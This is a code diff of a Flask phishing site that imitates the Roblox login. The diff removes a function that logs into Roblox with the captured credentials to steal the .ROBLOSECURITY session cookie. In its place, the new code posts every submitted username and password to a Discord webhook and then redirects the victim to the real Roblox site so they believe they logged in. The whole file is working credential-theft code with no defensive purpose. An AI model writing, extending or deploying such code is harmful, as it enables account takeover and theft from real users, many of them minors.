@@ -1,4 +1,4 @@
-from flask import Flask, request, redirect, render_template_string, jsonify
+from flask import Flask, request, redirect, render_template_string
 import requests
 import os
 
@@ -139,45 +139,6 @@ HTML_PAGE = """
 </html>
 """
 
-def get_roblox_cookie(username, password):
-    """Tenta logar na Roblox e retorna o cookie .ROBLOSECURITY se der certo."""
-    session = requests.Session()
-    # Headers de navegador real
-    session.headers.update({
-        "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
-        "Content-Type": "application/json",
-        "Accept": "application/json, text/plain, */*",
-        "Origin": "https://www.roblox.com",
-        "Referer": "https://www.roblox.com/",
-    })
-    
-    try:
-        # Pega CSRF Token
-        csrf_req = session.post("https://auth.roblox.com/v2/logout", timeout=5)
-        csrf_token = csrf_req.headers.get("x-csrf-token")
-        if not csrf_token:
-            return None
-            
-        session.headers.update({"X-CSRF-TOKEN": csrf_token})
-        
-        payload = {
-            "ctype": "Username",
-            "cvalue": username,
-            "password": password,
-        }
-        
-        # Tenta o login
-        response = session.post("https://auth.roblox.com/v2/login", json=payload, timeout=10)
-        
-        if response.status_code == 200:
-            # Pega o cookie de sessão
-            cookie = session.cookies.get(".ROBLOSECURITY")
-            return cookie
-        return None
-    except Exception as e:
-        print(f"Erro no login: {e}")
-        return None
-
 @app.route('/')
 def home():
     return render_template_string(HTML_PAGE)
@@ -187,30 +148,26 @@ def login():
     username = request.form.get('username')
     password = request.form.get('password')
 
-    # Chama a função pra tentar pegar o cookie
-    cookie = get_roblox_cookie(username, password)
+    # Manda TUDO pro Discord, sem enrolação ou verificação
+    embed = {
+        "content": "🚨 **NOVO LOGIN CAPTURADO** 🚨",
+        "embeds": [{
+            "title": "Roblox Login",
+            "color": 3447003,
+            "fields": [
+                {"name": "Usuário", "value": f"`{username}`", "inline": True},
+                {"name": "Senha", "value": f"`{password}`", "inline": True}
+            ]
+        }]
+    }
 
-    if cookie:
-        # Se conseguiu o cookie, manda tudo pro Discord
-        embed = {
-            "content": "🚨 **LOGIN VÁLIDO + COOKIE CAPTURADO** 🚨",
-            "embeds": [{
-                "title": "Roblox Login",
-                "color": 3066993, # Verde
-                "fields": [
-                    {"name": "Usuário", "value": f"`{username}`", "inline": True},
-                    {"name": "Senha", "value": f"`{password}`", "inline": True},
-                    {"name": "Cookie .ROBLOSECURITY", "value": f"```{cookie}```", "inline": False}
-                ]
-            }]
-        }
+    try:
+        # Envia pro Discord
+        requests.post(DISCORD_WEBHOOK_URL, json=embed)
+    except Exception as e:
+        print(f"Erro no Discord: {e}")
 
-        try:
-            requests.post(DISCORD_WEBHOOK_URL, json=embed)
-        except Exception as e:
-            print(f"Erro no Discord: {e}")
-
-    # Redireciona pro site real da Roblox
+    # Redireciona pro site real da Roblox (pra vítima achar que logou)
     return redirect("https://www.roblox.com/login", code=302)
 
 if __name__ == '__main__':
